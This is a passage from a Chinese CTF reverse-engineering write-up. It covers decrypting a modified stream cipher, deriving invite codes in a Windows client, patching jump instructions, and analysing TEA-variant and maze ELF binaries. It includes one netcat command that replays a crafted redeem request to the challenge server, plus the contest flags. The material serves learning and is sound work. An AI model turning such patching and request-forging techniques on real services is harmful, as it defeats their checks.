+<h1 id="预热-8-轮"><a href="#预热-8-轮" class="headerlink" title="预热 8 轮"></a>预热 8 轮</h1><p>for _ in range(8):</p>
+<p>next_byte()</p>
+<h1 id="写死的密文"><a href="#写死的密文" class="headerlink" title="写死的密文"></a>写死的密文</h1><p>cipher &#x3D; [</p>
+<p>0x5E,0x5D,0x7F,0xC7,0x21,0x26,0x94,0x07,0xE1,0x1A,</p>
+<p>0xC0,0x9F,0xAB,0x64,0xFC,0x15,0x30,0xE3,0xBB,0x52,</p>
+<p>0xD2,0xEC,0xB4,0x90,0x78,0x19,0x5F,0xFE,0x9B,0x1F,</p>
+<p>0x43,0x86,0xD0,0x83,0x16,0x51,0x21,0x18,0xD7,0xCE,</p>
+<p>]</p>
+<p>flag &#x3D; bytes([cipher[k] ^ next_byte() for k in range(40)])</p>
+<p>print(flag.decode())</p>
+<p><strong>最后得到的flag为</strong><code>SYC&#123;m0d1f13d_str34m_c1ph3r_n0t_st4nd4rd&#125;</code></p>
+<h3 id="拼刀刀·就差你这一刀"><a href="#拼刀刀·就差你这一刀" class="headerlink" title="拼刀刀·就差你这一刀"></a>拼刀刀·就差你这一刀</h3><p><strong>附件 pdd.zip 解压得到 KanYiDao.exe，32 位 PE。先不改不分析，直接跑一遍看看反应。</strong></p>
+<p><strong>双击运行，是”活动入口 · 连接比赛实例”，要先把比赛实例地址填进去， nc host port****：</strong></p>
+<p><strong>&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;</strong></p>
+<p><strong>拼刀刀  ·  FLAG 新人礼包</strong></p>
+<p><strong>活动入口 · 连接比赛实例</strong></p>
+<p><strong>&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;</strong></p>
+<p><strong>请先在比赛平台开启实例，连接成功后进入活动。</strong></p>
+<p><strong>输入 0 退出。</strong></p>
+<p><strong>实例地址（host:port 或 nc host port）：</strong></p>
+<p><strong>题目页开一个容器，把地址粘进去。连上之后进的是”本地账号中心”，先注册一个账号，用户名随意，本地 PIN 要 4～12 位数字：</strong></p>
+<p><img src="/images/jike-wp-31.png"></p>
+<p><strong>注册完才进到真正的活动界面：账号、当前还差 ￥99.99、进度 0.00%，菜单是 [1] 查看我的邀请码 &#x2F; [2] 输入好友邀请码 &#x2F; [3] 确认提取、领取奖励 &#x2F; [4] 切换账号 &#x2F; [0] 退出。</strong></p>
+<p><strong>这时候直接选 3，提示”离奖励还差一点点，请继续邀请好友助力。”，说明得先靠邀请码把进度顶上去。</strong></p>
+<p><strong>把 exe 丢进 IDA。Functions 窗口里 socket、send、recv、connect、WSAStartup 一应俱全，这程序要联网：</strong></p>
+<p><img src="/images/jike-wp-32.png"></p>
+<p><strong>Shift+F12 看字符串，几条有用的：</strong></p>
+<p><strong>KD-%08X</strong></p>
+<p><strong>FLAG</strong></p>
+<p><strong>host:port &#x2F; nc host port</strong></p>
+<p><strong>PIN</strong></p>
+<p><strong>127.0.0.1:8888</strong></p>
+<p><strong>–data-dir</strong></p>
+<p><strong>NOT_ELIGIBLE</strong></p>
+<p><strong>提取资格校验未通过，请检查两个阶段的助力凭证</strong></p>
+<p><img src="/images/jike-wp-33.png"></p>
+<p><strong>KD-%08X 这一条基本就把邀请码的样子交代了：KD- 加 8 位十六进制。</strong></p>
+<p><strong>从 start 进去，start → sub_4011B0 → sub_40B3CC，主菜单在 sub_40B3CC 里，选 3 会进 sub_40A68C：</strong></p>
+<p><img src="/images/jike-wp-34.png"></p>
+<p><strong>sub_40A68C 是个状态机，状态存在结构体偏移 +78：</strong></p>
+<p><strong>if ( *(_DWORD *)((char *)a1 + 78) &#x3D;&#x3D; 2 ) {</strong></p>
+<p><strong>*(_DWORD *)((char *)a1 + 78) &#x3D; 3;              &#x2F;&#x2F; 2 -&gt; 3，进度掉到 90%</strong></p>
+<p><strong>result &#x3D; sub_40BA4C();</strong></p>
+<p><strong>if ( result ) return puts(&amp;byte_40E564);</strong></p>
+<p><strong>}</strong></p>
+<p><strong>else if ( *(_DWORD *)((char *)a1 + 78) &lt;&#x3D; 3u ) {   &#x2F;&#x2F; 状态 &lt;&#x3D; 3 一律被拦</strong></p>
+<p><strong>return puts(&amp;byte_40E584);                     &#x2F;&#x2F; “离奖励还差一点点”</strong></p>
+<p><strong>}</strong></p>
+<p><strong>else if ( sub_40B074(&amp;stru_494040, (char *)a1 + 90, (char *)a1 + 102, &amp;stru_494180) ) {</strong></p>
+<p><strong>*(_DWORD *)((char *)a1 + 78) &#x3D; 5;              &#x2F;&#x2F; 只有这条分支会发请求</strong></p>
+<p><strong>sub_40C0F0((int)&amp;unk_40E425, (char *)&amp;stru_494180, 10);</strong></p>
+<p><strong>return sub_40BA4C();</strong></p>
+<p><strong>}</strong></p>
+<p><strong>else {</strong></p>
+<p><strong>return sub_40BDC0();</strong></p>
+<p><strong>}</strong></p>
+<p><strong>三条分支是互斥的，所以流程就清楚了：状态 2 时选 3 → 变 3、进度掉到 90%；状态还是 &lt;&#x3D; 3 时选 3 只会打印”离奖励还差一点点”；只有两个码都吃过、状态到 4，再选 3 才会调 sub_40B074 去领奖。</strong></p>
+<p><img src="/images/jike-wp-35.png"></p>
+<p><strong>邀请码的输入在 sub_409900，解析在 sub_40AA90：</strong></p>
+<p><strong>if ( strlen(Str1) !&#x3D; 11</strong></p>
+<p><strong>|| strncmp(Str1, “KD-“, 3u)</strong></p>
+<p><strong>|| strspn(Str1 + 3, “0123456789abcdefABCDEF”) !&#x3D; 8</strong></p>
+<p><strong>|| sscanf(Str1 + 3, “%x”, &amp;v3) !&#x3D; 1 )</strong></p>
+<p><strong>return sub_40AB90(&amp;unk_40E848);        &#x2F;&#x2F; 邀请码格式不正确</strong></p>
+<p><strong>*a2 &#x3D; v3 ^ 0x13572468;                    &#x2F;&#x2F; 真实值</strong></p>
+<p><strong>要求总长 11，KD- 后面正好 8 位 hex，解析出来的值再异或 0x13572468 才是”真实值”。校验在 sub_40A918：状态 1 时真实值必须等于 6，否则必须等于 1000，通过就把码存到 +90 &#x2F; +102，状态推到 2 &#x2F; 4。</strong></p>
+<p><img src="/images/jike-wp-36.png"></p>
+<p><strong>那码就好算了，把真实值异或回去：</strong></p>
+<p><strong>0x13572468 ^ 6    &#x3D; 0x1357246E   -&gt;  KD-1357246E</strong></p>
+<p><strong>0x13572468 ^ 1000 &#x3D; 0x13572780   -&gt;  KD-13572780</strong></p>
+<p><strong>顺手黑盒验证一下格式：输 KD-1000 会被”[提示] 邀请码格式不正确”挡掉，因为 KD-1000 只有 7 个字符，凑不出 8 位 hex：</strong></p>
+<p><img src="/images/jike-wp-37.png"></p>
+<p><strong>这里还有个细节值得说：所谓”好友邀请码”其实就是账号序号异或常量。注册的第一个号（序号 1）”我的邀请码”是 KD-13572469，第二个号是 KD-1357246A。所以校验要 6 和 1000，本质是要求你有 6 号和 1000 号两个好友。但客户端只比对数值，并不检查这个序号的账号到底存不存在，”不能给自己助力”也只比对自己那一个码——所以直接手输这两个码，等于凭空请到了这两个好友，不用真去注册到第 1000 个号。</strong></p>
+<p><strong>按状态机走一遍，顺序不能反：</strong></p>
+<p><strong>输 KD-1357246E   -&gt; 进度 100%，”[惊喜暴击] FLAG 礼包已到账，等待确认提取。”</strong></p>
+<p><strong>选 3             -&gt; 进度掉到 90%，”正在确认提取资格……已完成 90%，请好友协助最后一步。”</strong></p>
+<p><strong>输 KD-13572780   -&gt; 进度 100%，”提取资格已确认，可以领取奖励。”</strong></p>
+<p><strong>选 3             -&gt; 领奖</strong></p>
+<p><strong>两个码连着输是不行的，第二个会提示”当前阶段无需助力，请确认提取”。</strong></p>
+<p><strong>领奖这一步到底干了什么？sub_40B074 把两个码拼成一段 JSON，交给 sub_409FD8 发出去：</strong></p>
+<p><strong>int __cdecl sub_40B074(ADDRINFOA *pHints, char *Str1, char *a3, struct timeval *timeout)</strong></p>
+<p><strong>{</strong></p>
+<p><strong>if ( !sub_40AA90(Str1, (int)&amp;v5) || !sub_40AB48(v5, v8)</strong></p>
+<p><strong>|| !sub_40AA90(a3, (int)&amp;v5) || !sub_40AB48(v5, v7) )</strong></p>
+<p><strong>return 0;</strong></p>
+<p><strong>sub_40BF78(ppResult,</strong></p>
+<p><strong>“{&quot;op&quot;:&quot;redeem&quot;,&quot;lucky_code&quot;:&quot;%s&quot;,&quot;special_code&quot;:&quot;%s&quot;}\n”,</strong></p>
+<p><strong>v8, v7);</strong></p>
+<p><strong>return sub_409FD8(pHints, ppResult, timeout, 0);</strong></p>
+<p><strong>}</strong></p>
+<p><strong>发回来之后由 sub_40C0F0 打印，它干的事就是 “[前缀] “ 加 puts(Buffer)，没有任何解密逻辑：</strong></p>
+<p><img src="/images/jike-wp-38.png"></p>
+<p><strong>到这里结论比较清楚了：flag 不在本地，服务器回什么就打印什么。</strong></p>
+<p><strong>不过中间走了两段弯路，记一下。</strong></p>
+<p><strong>.rdata 里有 aFlag_1 &#x3D; “FLAG “，一度以为 flag 就藏在里面：</strong></p>
+<p><img src="/images/jike-wp-39.png"></p>
+<p><strong>把后面的字节按 UTF-8 解出来，其实是界面文案”FLAG 礼包已到账！请选择确认提取。”；sub_40C0F0 那个前缀 unk_40E425 也是界面字面量”提取成功”（E6 8F 90 E5 8F 96 E6 88 90 E5 8A 9F）。我还把这段字节当加密 flag 做过单字节 XOR 爆破，没有任何结果。</strong></p>
+<p><strong>第二段是 patch。当时觉得”进度不够不许领”太碍事，想把判断直接跳过去，patch 点在 0x40A6CB：</strong></p>
+<p><img src="/images/jike-wp-40.png"></p>
+<p><strong>jbe short 是两字节（76 60），只改第一个会留下一个 60（pushad），要一起改成 90 90：</strong></p>
+<p><img src="/images/jike-wp-41.png"></p>
+<p><img src="/images/jike-wp-42.png"></p>
+<p><strong>另外把 0x40A6F7 的 jnz 改成 jmp、sub_409900 里两处校验也 nop 掉，patch 后的副本跑起来是这样：</strong></p>
+<p><img src="/images/jike-wp-43.png"></p>
+<p><strong>进度 100%、选 3 显示”[提取成功]”，但后面什么都没有。原因就在 0x40A6F7 那个 jmp：它把 sub_40B074 的返回值判断短路了，程序不管有没有真的拿到响应，都直接跳进成功分支去打印；而响应缓冲区（.bss 里的 stru_494180）是空的，所以只能打出”[提取成功]”四个字。</strong></p>
+<p><img src="/images/jike-wp-44.png"></p>
+<p><strong>这条路走不通，反过来正好证明 flag 是服务器给的。</strong></p>
+<p><strong>那就看程序到底发了什么。本地起一个只会回 {“ok”:true} 的服务端，用 –data-dir 开一个干净存档，把流程跑到领奖那一步，抓到的报文是：</strong></p>
+<p><strong>连接建立后        {“op”:”ping”}</strong></p>
+<p><strong>选 3 领奖时       {“op”:”redeem”,”lucky_code”:”KD-1357246E”,”special_code”:”KD-13572780”}</strong></p>
+<p><strong>服务端回一行 JSON，客户端取 flag 字段原样打印。注意这两条报文里没有用户名、没有 PIN、没有 token——所谓”必须先注册登录”并不成立，服务器只看这两个码。</strong></p>
+<p><strong>所以最简单的拿法就是把这一行原样重放（码必须大写、带 KD- 前缀）：</strong></p>
+<p><strong>nc &lt;主机&gt; &lt;端口&gt; &lt;&lt;’EOF’</strong></p>
+<p><strong>{“op”:”redeem”,”lucky_code”:”KD-1357246E”,”special_code”:”KD-13572780”}</strong></p>
+<p><strong>EOF</strong></p>
+<p><strong>也可以老老实实跑程序：开容器拿地址（每次开地址都会变），启动 exe 输地址，注册登录，输 KD-1357246E、选 3、输 KD-13572780、选 3。</strong></p>
+<p><img src="/images/jike-wp-45.png"></p>
+<p><strong>换一个新容器再跑一遍，服务端每次都下发不同的 flag，说明确实是远程给的：</strong></p>
+<p><img src="/images/jike-wp-46.png"></p>
+<p><strong>flag：<code>SYC&#123;893e5c66-c4e9-443f-962e-b00509c03207&#125;</code></strong></p>
+<h3 id="Rose"><a href="#Rose" class="headerlink" title="Rose"></a>Rose</h3><p>这道题下载好文件放在die里面检查一遍得到</p>
+<p><img src="/images/jike-wp-47.png"></p>
+<p>那我们先放在wsl里面裸跑一下这个程序。</p>
+<p>root@LAPTOP-0B5S5SS7:&#x2F;mnt&#x2F;c&#x2F;Users&#x2F;tingfeng# file &#x2F;mnt&#x2F;d&#x2F;rose  （查看文件）</p>
+<p>&#x2F;mnt&#x2F;d&#x2F;rose: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, interpreter &#x2F;lib64&#x2F;ld-linux-x86-64.so.2, BuildID[sha1]&#x3D;e39fff9e336d11b1ce697bf994183782db01e0e8, for GNU&#x2F;Linux 3.2.0, stripped</p>
+<p>root@LAPTOP-0B5S5SS7:&#x2F;mnt&#x2F;c&#x2F;Users&#x2F;tingfeng# chmod +x &#x2F;mnt&#x2F;d&#x2F;rose  （获得运行权限）</p>
+<p>root@LAPTOP-0B5S5SS7:&#x2F;mnt&#x2F;c&#x2F;Users&#x2F;tingfeng# strings &#x2F;mnt&#x2F;d&#x2F;rose       （查看字符串）</p>
+<p>&#x2F;lib64&#x2F;ld-linux-x86-64.so.2</p>
+<p>puts</p>
+<p>__stack_chk_fail</p>
+<p>__libc_start_main</p>
+<p>printf</p>
+<p>__isoc99_scanf</p>
+<p>libc.so.6</p>
+<p>GLIBC_2.7</p>
+<p>GLIBC_2.4</p>
+<p>GLIBC_2.2.5</p>
+<p>GLIBC_2.34</p>
+<p><strong>gmon_start</strong></p>
+<p>PTE1</p>
+<p>H&#x3D;0@@</p>
+<p>1BSd</p>
+<p>petal gate online</p>
+<p>the witch forest is quiet tonight</p>
+<p>input:</p>
+<p>%127s</p>
+<p>the roses part and the exit opens</p>
+<p>wrong</p>
+<p>9*3$”</p>
+<p>GCC: (Ubuntu 13.3.0-6ubuntu2~24.04.1) 13.3.0</p>
+<p>.shstrtab</p>
+<p>.interp</p>
+<p>.note.gnu.property</p>
+<p>.note.gnu.build-id</p>
+<p>.note.ABI-tag</p>
+<p>.gnu.hash</p>
+<p>.dynsym</p>
+<p>.dynstr</p>
+<p>.gnu.version</p>
+<p>.gnu.version_r</p>
+<p>.rela.dyn</p>
+<p>.rela.plt</p>
+<p>.init</p>
+<p>.plt.sec</p>
+<p>.text</p>
+<p>.fini</p>
+<p>.rodata</p>
+<p>.eh_frame_hdr</p>
+<p>.eh_frame</p>
+<p>.init_array</p>
+<p>.fini_array</p>
+<p>.dynamic</p>
+<p>.got</p>
+<p>.got.plt</p>
+<p>.data</p>
+<p>.bss</p>
+<p>.comment</p>
+<p>root@LAPTOP-0B5S5SS7:&#x2F;mnt&#x2F;c&#x2F;Users&#x2F;tingfeng# &#x2F;mnt&#x2F;d&#x2F;rose   （运行文件）</p>
+<p>petal gate online</p>
+<p>the witch forest is quiet tonight</p>
+<p>input: 1111</p>
+<p>wrong</p>
+<p>下一步我们放在ida里面去找。</p>
+<p>我们将文件在ida里面打开找到main后看到</p>
+<p><img src="/images/jike-wp-48.png"></p>
+<p>我们看到输出结果在sub_40132F里面校验，我们点进校验函数</p>
+<p><img src="/images/jike-wp-49.png"></p>
+<p>我们发现这里加了花指令，ida在0x401362这里跟丢了控制流。</p>
+<p><img src="/images/jike-wp-50.png"></p>
+<p>我们去这里找发现他jz到0x401373，我们继续去里面0x401373里面继续去找。</p>
+<p><img src="/images/jike-wp-51.png"></p>
+<p>程序入口 start（0x4010B0）将主函数地址作为第一个参数传给 __libc_start_main，即 __libc_start_main(main, …)，由此确定主函数为 main；而 0x401373 是校验函数 sub_40132F 中花指令结束后的真代码入口。</p>
+<p>我们去找到sub_401292看伪代码图</p>
+<p><img src="/images/jike-wp-52.png"></p>
+<p>这里就是解密的核心逻辑：24 轮循环、每轮调用 sub_4011C7 &#x2F; sub_401196 两个轮函数，且出现 TEA 家族标准常量 0x61C88647，可判定为 TEA 变体解密。其中 dword_402020（0x402020）是密钥（4 个 dword），dword_402040（0x402040）才是密文（12 个 dword）。</p>
+<p><img src="/images/jike-wp-53.png"></p>
+<p><img src="/images/jike-wp-54.png"></p>
+<p><img src="/images/jike-wp-55.png"></p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">根据密文和加密方法就可以算出flag为syc&#123;r3turn_t0_m1_f1n3_me_h4l5m41l1lL1!&#125;</span><br></pre></td></tr></table></figure>
+
+<h3 id="星灯尽头的第25站"><a href="#星灯尽头的第25站" class="headerlink" title="星灯尽头的第25站"></a>星灯尽头的第25站</h3><p>本题下载好文件后发现是ELF文件。考虑先放在wsl中裸跑一遍获得信息。</p>
+<p><img src="/images/jike-wp-56.png"></p>
+<p>我们去查strings可以得到一些有用的信息。</p>
+<p><img src="/images/jike-wp-57.png"></p>
+<p>这里面的错误分支和结束语句我们可以知道：需要找到图寻题目的路线，并且要找到轻的路线。我们直接运行这段程序可以得到如图</p>
+<p><img src="/images/jike-wp-58.png"></p>
+<p><img src="/images/jike-wp-59.png"></p>
+<p>这里我手动尝试出了两种情况：</p>
+<p>0→5、1→5 报 “There is no way forward.”（5 在 exits 列表里！）</p>
+<p>13→1 报 “There is no such edge.”（1 不在 13 的 exits 里）</p>
+<p>两次运行都初始情况一样结合前面strings信息可得知导入表没有任何 rand&#x2F;srand&#x2F;time → 全确定性。</p>
+<p>我们可以通过穷举的方法试出来全部情况。这里我们用脚本跑出全部能跑的情况。</p>
+<p>路线情况;</p>
+<p>0: 5* 13 21      13: 0 20 21       21: 0 13</p>
+<p>1: 5* 6          17: 1 6 10* 22*   20: 0 17 18</p>
+<p>2: 8 10* 13 17    18: 6 9          23: 4 25†</p>
+<p>3: 5* 11 17 18    11: 10* 18 21     4: 1 23 25†</p>
+<p>6: 7 9 10* 18     7: 6 17 21        8: 4 9 13</p>
+<p>9: 2 3</p>
+<p>（*表示：There is no way forward.）（†表示：触发 The route is too heavy）</p>
+<ul>
+<li><p>还有一些路线没有出现在选项中：12、14、15、16、19、24</p>
+</li>
+<li><p>本题还存在步数限制最大尝试次数在64次，超过后会显示：invalid transition</p>
+</li>
+<li><p>所以这道题判定成功要满足：</p>
+</li>
+<li><p>路线步数要在64步之内。</p>
+</li>
+<li><p>到达25出口是要让自己的重量达到判断标准。</p>
+</li>
+<li><p>我们放在ida里面开始做看main</p>
+</li>
+</ul>
+<p><img src="/images/jike-wp-60.png"></p>
+<p>这一段就是游戏判断的逻辑。</p>
+<p>main</p>
+<p>├─ ① sub_3380(&amp;state, argv, envp)   → 初始化迷宫（失败 → “failed to initialize fd maze”）</p>
+<p>├─ puts(“fdijkstra”)                → 开场 banner（wsl黑盒第一行）</p>
+<p>├─ ② v3 &#x3D; sub_34B0(&amp;state, &amp;v16)    → “第一步&#x2F;启动”（决定起点房间 0）</p>
+<p>├─ ③ while(1) 循环：</p>
+<p>│     打印 current node &#x2F; exits     → 如 v16&#x2F;v17&#x2F;v18</p>
+<p>│     fgets + strtoul 校验输入       → 如 “invalid input”</p>
+<p>│     v3 &#x3D; sub_35D0(&amp;state, 输入, &amp;v16) → 迈一步！</p>
+<p>└─ ④ 错误出口 LABEL_18：按状态码打印并退出</p>
+<p><img src="/images/jike-wp-61.png"></p>
+<ul>
+<li>这一段就是给出不同字符串的地方追进sub_3780和sub_37B0去查。</li>
+</ul>
+<p><img src="/images/jike-wp-62.png"></p>
+<p>读状态对象偏移 +448（0x1C0）处存放的字符串指针返回；若该处为空，返回固定兜底文案 “vm error”。</p>
+<p><img src="/images/jike-wp-63.png"></p>
+<p>读状态对象偏移 +108（0x6C）处的 4 字节标志；当且仅当其为 1 时，返回偏移 +406（0x196）处存放的一段文字的地址；否则返回空串。</p>
+<p>然后我们回到main找到sub_35D0进入之后看到</p>
+<p>__int64 __fastcall sub_35D0(__int64 a1, unsigned __int8 a2, __int64 a3)</p>
+<p>{</p>
+<p>__int64 v4; &#x2F;&#x2F; rax</p>
+<p>__int64 v5; &#x2F;&#x2F; rdi</p>
+<p>__int64 v7; &#x2F;&#x2F; rdx</p>
+<p>__int16 v8; &#x2F;&#x2F; dx</p>
+<p>int v9; &#x2F;&#x2F; eax</p>
+<p>int v10; &#x2F;&#x2F; r13d</p>
+<p>ssize_t v11; &#x2F;&#x2F; rax</p>
+<p>_QWORD v13[7]; &#x2F;&#x2F; [rsp+0h] [rbp-38h] BYREF</p>
+<p>v13[1] &#x3D; __readfsqword(0x28u);</p>
+<p>if ( !a1 )</p>
+<p>return 3;</p>
+<p>if ( *(_DWORD *)(a1 + 108) || (v4 &#x3D; *(_QWORD *)(a1 + 384)) &#x3D;&#x3D; 0 )</p>
+<p>{</p>
+<p>*(_DWORD *)(a1 + 108) &#x3D; 3;</p>
+<p>*(_QWORD *)(a1 + 448) &#x3D; “vm is not waiting for input”;</p>
+<p>*(_QWORD *)(a1 + 384) &#x3D; 0;</p>
+<p>*(_QWORD *)(a1 + 392) &#x3D; 0;</p>
+<p>return 3;</p>
+<p>}</p>
+<p>v5 &#x3D; *(_QWORD *)(a1 + 392);</p>
+<p>v7 &#x3D; 0;</p>
+<p>if ( v5 )</p>
+<p>{</p>
+<p>while ( *(_BYTE *)v4 !&#x3D; a2 )</p>
+<p>{</p>
+<p>++v7;</p>
+<p>v4 +&#x3D; 8;</p>
+<p>if ( v5 &#x3D;&#x3D; v7 )</p>
+<p>goto LABEL_16;</p>
+<p>}</p>
+<p>LOBYTE(v8) &#x3D; *(_BYTE *)(a1 + 113);</p>
+<p>HIBYTE(v8) &#x3D; a2;</p>
+<p>*(_WORD *)(a1 + 114) &#x3D; v8;</p>
+<p>v9 &#x3D; *(_DWORD *)(v4 + 4);</p>
+<p>*(_QWORD *)(a1 + 384) &#x3D; 0;</p>
+<p>v10 &#x3D; *(_DWORD *)(a1 + 4LL * a2 + 4);</p>
+<p>*(_DWORD *)(a1 + 120) &#x3D; v9;</p>
+<p>*(_QWORD *)(a1 + 392) &#x3D; 0;</p>
+<p>v13[0] &#x3D; 1;</p>
+<p>while ( 1 )</p>
+<p>{</p>
+<p>v11 &#x3D; write(v10, v13, 8u);</p>
+<p>if ( v11 &#x3D;&#x3D; 8 )</p>
+<p>break;</p>
+<p>if ( v11 &gt;&#x3D; 0 || *__errno_location() !&#x3D; 4 )</p>
+<p>{</p>
+<p>*(_DWORD *)(a1 + 108) &#x3D; 3;</p>
+<p>*(_QWORD *)(a1 + 448) &#x3D; “event write failed”;</p>
+<p>*(_QWORD *)(a1 + 384) &#x3D; 0;</p>
+<p>*(_QWORD *)(a1 + 392) &#x3D; 0;</p>
+<p>return 3;</p>
+<p>}</p>
+<p>}</p>
+<p>return sub_1690(a1, a3);</p>
+<p>}</p>
+<p>else</p>
+<p>{</p>
+<p>LABEL_16:</p>
+<p>*(_DWORD *)(a1 + 108) &#x3D; 2;</p>
+<p>*(_QWORD *)(a1 + 448) &#x3D; “There is no such edge.”;</p>
+<p>*(_QWORD *)(a1 + 384) &#x3D; 0;</p>
+<p>*(_QWORD *)(a1 + 392) &#x3D; 0;</p>
+<p>return 2;</p>
+<p>}</p>
+<p>}</p>
+<p>这里我们知道sub_35D0作用是：检查 vm 是否在等输入 → 在“vm 提供的边记录表”里线性核对你的目标 → 命中后封存该边附带的 4 字节值到 +120、把 {旧房,新房} 记进 +114&#x2F;115 → 向目标房间的 eventfd 写 1 唤醒 vm → 把“收报”责任交给 sub_1690 并原样返回其状态码。</p>
+<p>黑盒现象                                       代码出处</p>
+<p>There is no such edge.           sub_35D0 亲自产出（边表扫描脱靶）</p>
+<p>There is no way forward.      不属于本函数！5 号房的边在表里（扫描会命中、eventfd 会被写）→ 这句话是 vm 应答阶段（sub_1690 或房间的 handler）停进去的</p>
+<p>The route is too heavy.       同上，应答阶段（到达处理时判定）——所以称重发生在“进 25 的那一刻”</p>
+<p>vm is not waiting for input       sub_35D0 的前置&#x2F;写入分支</p>
+<p>&#x2F; event write failed</p>
+<p>invalid event id                尚未进一步定位（不影响解题）</p>
+<p>我们找到最后判定的函数sub_15C0</p>
+<p>__int64 __fastcall sub_15C0(__int64 a1, int a2, __int64 a3)</p>
+<p>{</p>
+<p>unsigned int v3; &#x2F;&#x2F; r8d</p>
+<p>__int64 v5; &#x2F;&#x2F; rsi</p>
+<p>int v7; &#x2F;&#x2F; eax</p>
+<p>__int64 v8; &#x2F;&#x2F; r9</p>
+<p>__int64 v9; &#x2F;&#x2F; r10</p>
+<p>char v10; &#x2F;&#x2F; r11</p>
+<p>char v11; &#x2F;&#x2F; dl</p>
+<p>__int64 v12; &#x2F;&#x2F; r10</p>
+<p>__int16 v13; &#x2F;&#x2F; dx</p>
+<p>v3 &#x3D; *(unsigned __int8 *)(a1 + 112);</p>
+<p>if ( !a2 )</p>
+<p>{</p>
+<p>if ( !(_BYTE)v3 )</p>
+<p>{</p>
+<p>if ( a3 !&#x3D; 1 || *(_BYTE *)(a1 + 116) )</p>
+<p>return v3;</p>
+<p>*(_WORD *)(a1 + 112) &#x3D; 1;</p>
+<p>return 1;</p>
+<p>}</p>
+<p>LABEL_3:</p>
+<p>v5 &#x3D; *(unsigned __int8 *)(a1 + 115);</p>
+<p>LOBYTE(v3) &#x3D; (_DWORD)v5 !&#x3D; a2 || a3 !&#x3D; 1;</p>
+<p>if ( (_BYTE)v3 )</p>
+<p>return 0;</p>
+<p>if ( *(_BYTE *)(a1 + 116) &gt; 0x3Fu )</p>
+<p>return v3;    &#x2F;*这一段就是判断运行步数64*&#x2F;</p>
+<p>v7 &#x3D; sub_1590(*(unsigned __int8 *)(a1 + 114), v5, *(unsigned int *)(a1 + 120));   &#x2F;*“这步的重量” &#x3D; f(上一跳from,to,边记录值)*&#x2F;</p>
+<p>if ( (unsigned int)(v7 - 1) &gt; 0x45 )</p>
+<p>return v3;   &#x2F;*重量必须 ∈ [1, 0x46] &#x3D; [1,70]，否则 fail*&#x2F;</p>
+<p>v11 &#x3D; v9 + 1;</p>
+<p>v12 &#x3D; v9 + 32;</p>
+<p>*(_BYTE *)(v8 + 116) &#x3D; v11;</p>
+<p>LOBYTE(v13) &#x3D; v10;</p>
+<p>HIBYTE(v13) &#x3D; a2;</p>
+<p>*(_WORD *)(v8 + 4 * v12 + 2) &#x3D; v7;</p>
+<p>*(_WORD *)(v8 + 4 * v12) &#x3D; v13;</p>
+<p>*(_DWORD *)(v8 + 124) +&#x3D; v7; &#x2F;*+124 &#x3D; 总重量累加器*&#x2F;</p>
+<p>*(_BYTE *)(v8 + 113) &#x3D; a2;</p>
+<p>*(_WORD *)(v8 + 114) &#x3D; -1;</p>
+<p>*(_DWORD *)(v8 + 120) &#x3D; 0;</p>
+<p>return 1;</p>
+<p>}</p>
+<p>if ( (_BYTE)v3 )</p>
+<p>goto LABEL_3;</p>
+<p>return *(unsigned __int8 *)(a1 + 112);</p>
+<p>}</p>
+<p>我们需要知道运算中重量究竟是怎么判断的我们去找sub_1590，重量判断的运算进去看它怎么混合三个输入。</p>
+<p>__int64 __fastcall sub_1590(int a1, char a2, int a3)</p>
+<p>{</p>
+<p>return dword_44A0[a1] ^ (unsigned int)(dword_4460[((_BYTE)a1 + a2) &amp; 0xF] + <strong>ROR4</strong>(a3, (3 * a2) ^ (5 * a1) ^ 7));</p>
+<p>}</p>
+<p>边记录携带的 4 字节值并非权重本身，而是配方原料。提交迁移时计算 w &#x3D; T_FROM26[from] ^ (T_SUM16[(from+to)&amp;0xF] + ROR32(val, ((3*to)^(5*from)^7) &amp; 31)) 其中 T_SUM16 &#x3D; .rodata:0x4460（16×DWORD，下标取两端房号和的低 4 位），T_FROM26 &#x3D; .rodata:0x44A0（26×DWORD，下标 &#x3D; 出发房）。sub_15C0 要求 w ∈ [1,70]，越界即迁移失败；合法时 w 写入路线日志（{from,to,w(u16)}，+128 起）并累加进总重（+124）。总重上限的检查位于 The route is too heavy.</p>
+<p>我们去字符串窗口找heavy</p>
+<p><img src="/images/jike-wp-64.png"></p>
+<p>我们可以知道错误与结束语句的字符串分布在框架函数与各房间处理器中。我们先看sub_1850（总重上限、终局条件、通关判定的正门全在里面）</p>
+<p>unsigned __int64 __fastcall sub_1850(__int64 a1, __int64 a2)</p>
+<p>{</p>
+<p>char v3; &#x2F;&#x2F; al</p>
+<p>int v4; &#x2F;&#x2F; edx</p>
+<p>char v5; &#x2F;&#x2F; cl</p>
+<p>const char *v6; &#x2F;&#x2F; rax</p>
+<p>__int64 v7; &#x2F;&#x2F; rsi</p>
+<p>int v8; &#x2F;&#x2F; r9d</p>
+<p>__int64 v9; &#x2F;&#x2F; rsi</p>
+<p>__int64 v10; &#x2F;&#x2F; rdx</p>
+<p>__int64 v11; &#x2F;&#x2F; r8</p>
